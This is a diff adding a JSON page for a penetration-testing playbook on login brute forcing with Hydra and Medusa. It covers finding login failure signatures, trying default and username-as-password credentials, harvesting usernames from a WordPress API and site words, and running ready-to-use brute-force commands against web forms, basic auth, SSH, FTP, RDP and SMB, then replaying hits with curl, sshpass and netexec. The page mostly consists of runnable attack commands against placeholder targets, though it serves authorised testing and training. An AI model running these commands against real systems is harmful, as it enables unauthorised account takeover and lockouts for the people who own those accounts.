@@ -1,0 +1,373 @@
+{
+ "slug": "login-bruteforce",
+ "title": "Login Brute Forcing — Hydra & Medusa",
+ "navTitle": "",
+ "icon": "🔑",
+ "sector": "web",
+ "group": "web",
+ "groupLabel": "Web Attacks",
+ "kind": "web",
+ "order": 110,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "bruteforce"
+ ],
+ "description": "brute forcing is the last resort after enumeration, not the first move. A valid username from the web app, a password policy you understand, and the right failure signature turn an impossible guessing problem into a few thousand requests. This page covers finding the login surface, testing defaults and username-as-password, building a small targeted list, driving Hydra and Medusa, and stopping before you lock the account.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "login-bruteforce-detect-the-login-surface",
+   "title": "Detect the login surface",
+   "rawTitle": "Detect the login surface",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "login-bruteforce-01",
+     "n": "01",
+     "title": "Baseline the login and read its failure",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -i \"http://<TARGET_IP>/login\" | head -30\ncurl -sS -i -d \"username=admin&password=wrongpass\" \"http://<TARGET_IP>/login\" | grep -Ei \"invalid|incorrect|failed|HTTP/|location\"\ncurl -sS -i -d \"username=admin&password=wrongpass\" \"http://<TARGET_IP>/login\" -o /dev/null -w \"%{http_code}\\n\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the form field names, the failure string, and whether a bad login returns `200` with an error or a `302` back to the form. Both are usable, but the rule must match.",
+      "decision": "the failure is a string → use `F=` in Hydra. Failure is a redirect → use `S=` or compare the absence of a session cookie.",
+      "next": "Step 02.",
+      "mistake": "matching `S=200`. Almost every response is 200, including failures, so Hydra reports every attempt as a hit.",
+      "evidence": "the form HTML, the failure string or status, and the field names (`username`, `pass`, `user`, `pwd` vary)."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bruteforce",
+     "tags": [
+      "bruteforce"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "login-bruteforce-02",
+     "n": "02",
+     "title": "Try defaults and username-as-password first",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# never a waste: empty password and password == username\nmedusa -h <TARGET_IP> -U users.txt -e ns -M ssh -v 4\nhydra -l admin -p admin <TARGET_IP> ssh -t 4\ncurl -sS -i -d \"username=admin&password=admin\" \"http://<TARGET_IP>/login\" | grep -Ei \"invalid|incorrect|dashboard|logout\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`(empty)` or `user:user` succeeding, or a dashboard/logout link after the default pair.",
+      "decision": "a default works → log in and enumerate the app. Nothing → build a list from what the app already told you (Step 03).",
+      "next": "Step 03.",
+      "mistake": "skipping this and launching rockyou. Defaults and username-as-password are common enough to test in seconds.",
+      "evidence": "the credential pair, the service, and the response that proves the login."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bruteforce",
+     "tags": [
+      "bruteforce"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "login-bruteforce-03",
+     "n": "03",
+     "title": "Build a small, targeted credential list",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# usernames harvested from the app, not guessed\ncurl -sS \"http://<TARGET_IP>/wp-json/wp/v2/users\" | jq -r '.[].slug' > users.txt\n# words that appear on the site itself\ncewl -d 2 -m 5 -w site-words.txt \"http://<TARGET_IP>/\"\n# short policy guesses around a discovered name\nprintf '%s\\n' 'Summer2026!' 'Winter2026!' 'Company123!' > policy-guesses.txt\nwc -l users.txt site-words.txt policy-guesses.txt"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a handful of plausible usernames and a password list small enough to finish inside the engagement window.",
+      "decision": "the policy is known (length, rotation, complexity) → generate around it. Unknown → try a short common list before rockyou.",
+      "next": "Step 04.",
+      "mistake": "brute forcing a user list you invented. A username found in an API, author archive, or email is worth more than a thousand guesses.",
+      "evidence": "where each username came from, the password policy, and the final list sizes."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bruteforce",
+     "tags": [
+      "bruteforce"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "login-bruteforce-attack-the-login",
+   "title": "Attack the login",
+   "rawTitle": "Attack the login",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "login-bruteforce-04",
+     "n": "04",
+     "title": "Hydra against a web form",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "hydra -l admin -P passwords.txt <TARGET_IP> http-post-form \\\n  \"/login:username=^USER^&password=^PASS^:F=Invalid credentials\" -t 4 -f -V\nhydra -L users.txt -P passwords.txt <TARGET_IP> http-post-form \\\n  \"/login:username=^USER^&password=^PASS^:S=302\" -t 4 -f\nhydra -l admin -P passwords.txt <TARGET_IP> http-post-form \\\n  \"/login:username=^USER^&password=^PASS^:F=Invalid:H=Cookie\\: session=abc123\" -t 4 -f"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "the login form fields, the failure string, and a short credential list. Brute forcing is noisy and can lock accounts; confirm the policy in Step 01.",
+      "lookFor": "`[200][http-post-form] host:... login:... password:...`, then a login you can reproduce by hand.",
+      "decision": "a hit → log in and move on. Constant false positives → the failure rule is wrong; re-check Step 01. Lockout messages → stop and slow down.",
+      "next": "authenticated enumeration, or Step 06 to verify.",
+      "mistake": "leaving `-t 16` on a small app. Four threads is enough; high concurrency causes lockouts and dropped connections.",
+      "evidence": "the full Hydra command, the hit, and a manual login with the same pair."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bruteforce",
+     "tags": [
+      "bruteforce"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "login-bruteforce-05",
+     "n": "05",
+     "title": "Basic auth and network services",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "hydra -L users.txt -P passwords.txt <TARGET_IP> http-get -f -t 4\nhydra -L users.txt -P passwords.txt <TARGET_IP> ssh -t 4 -f\nhydra -L users.txt -P passwords.txt -s 2121 <TARGET_IP> ftp -t 4 -f\nhydra -l administrator -P passwords.txt <TARGET_IP> rdp -t 2 -f\nmedusa -h <TARGET_IP> -U users.txt -P passwords.txt -M smb -t 2 -f"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "service-specific success lines, then a real login with `ssh`, `ftp`, `xfreerdp` or `netexec`.",
+      "decision": "SSH works → use the shell. SMB works → check shares and local admin rights. RDP works → move to the Windows workflow.",
+      "next": "the matching service page (SSH, SMB, RDP, WinRM).",
+      "mistake": "running high thread counts against SSH or RDP. OpenSSH `MaxStartups` and NLA timeouts will drop attempts and produce false negatives.",
+      "evidence": "the service, the credential, and the successful protocol login."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bruteforce",
+     "tags": [
+      "bruteforce"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "login-bruteforce-06",
+     "n": "06",
+     "title": "Verify, then stop",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -c cookies.txt -d \"username=<USERNAME>&password=<PASSWORD>\" \"http://<TARGET_IP>/login\" -L | grep -Ei \"logout|dashboard\"\nsshpass -p '<PASSWORD>' ssh <USERNAME>@<TARGET_IP> 'id'\nnetexec smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' --shares"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a session cookie and authenticated content, `uid=` over SSH, or readable shares over SMB.",
+      "decision": "the credential reproduces by hand → record it and stop the brute force. It does not → it was a false positive; fix the rule before continuing.",
+      "next": "authenticated enumeration on the target service.",
+      "mistake": "treating one tool's hit as truth. Replaying it by hand is the only confirmation that matters.",
+      "evidence": "the manual login, the account's privileges, and the command that proved it."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bruteforce",
+     "tags": [
+      "bruteforce"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "login-bruteforce-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "Failure string known",
+       "Hydra `F=` rule (Step 04)",
+       "Use `S=200`"
+      ],
+      [
+       "Failure is a redirect",
+       "`S=302` or cookie check",
+       "Assume every redirect is success"
+      ],
+      [
+       "Usernames found in the app",
+       "Small targeted list (Step 03)",
+       "Guess a user list"
+      ],
+      [
+       "Default or `user:user` works",
+       "Stop and log in (Step 02)",
+       "Keep brute forcing"
+      ],
+      [
+       "Lockout message appears",
+       "Stop, slow down, use discovered creds",
+       "Raise the thread count"
+      ],
+      [
+       "Hit from Hydra",
+       "Replay by hand (Step 06)",
+       "Report it unverified"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "login-bruteforce-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "Every attempt is a hit",
+       "Failure rule matches failures",
+       "Use `F=` with the exact string"
+      ],
+      [
+       "No hits but creds are valid",
+       "Field names or encoding wrong",
+       "Capture the real request in a proxy"
+      ],
+      [
+       "`302` on every try",
+       "App redirects failures too",
+       "Match the `Location` or a cookie"
+      ],
+      [
+       "SSH attempts drop",
+       "`MaxStartups`",
+       "`-t 4` or lower"
+      ],
+      [
+       "RDP is slow or times out",
+       "NLA / CredSSP",
+       "`-t 2`, longer timeout"
+      ],
+      [
+       "Account locked",
+       "Too many attempts",
+       "Stop, wait, use another account"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "login-bruteforce-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The login URL, field names, and exact failure signature.",
+      "Where usernames came from and the password policy.",
+      "The brute-force command, thread count, and list sizes.",
+      "The hit and the manual login that reproduced it.",
+      "The account's privileges and any lockout observed."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "login-bruteforce-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`hydra -h`, `man hydra`, `medusa -h`.",
+      "Hydra:",
+      "Medusa:",
+      "OWASP authentication cheat sheet:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "login-bruteforce-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `hydra`. `medusa` is not installed here, so its steps name the package and the equivalent Hydra form. No target was contacted, so every step is **Documented**. Success rules, lockout behaviour and thread limits are environment dependent; Steps 04–06 are **Advanced** and generate authentication traffic."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 6,
+ "commandCount": 6
+}
